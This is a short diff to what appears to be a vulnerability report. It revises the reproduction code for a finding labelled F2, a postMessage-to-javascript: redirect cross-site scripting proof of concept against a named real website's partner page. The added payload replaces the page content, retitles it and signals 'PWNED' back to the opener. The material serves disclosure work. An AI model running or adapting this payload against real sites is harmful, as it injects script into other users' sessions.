@@ -21,7 +21,8 @@ Reproduction of F2 without this page:
 
 ```js
 w = window.open("https://www.leboncoin.fr/partners/gift-card-apple");
-// post every ~700ms until the listener registers; the payload confirms back:
-w.postMessage({redirect:"javascript:void(window.opener.postMessage('PWNED','*'),document.title='PWNED')"}, "*");
+// post every ~700ms until the listener registers; the payload paints the popup red,
+// retitles it, confirms back to the opener, then alerts:
+w.postMessage({redirect:"javascript:(function(){document.body.innerHTML='<h1 style=color:red>XSS on '+location.host+'</h1>';document.title='PWNED';window.opener.postMessage('PWNED','*');setTimeout(function(){alert('XSS on '+location.host)},150)})()"}, "*");
 // your page: addEventListener("message", e => { if (e.data === "PWNED") /* XSS confirmed */ })
 ```
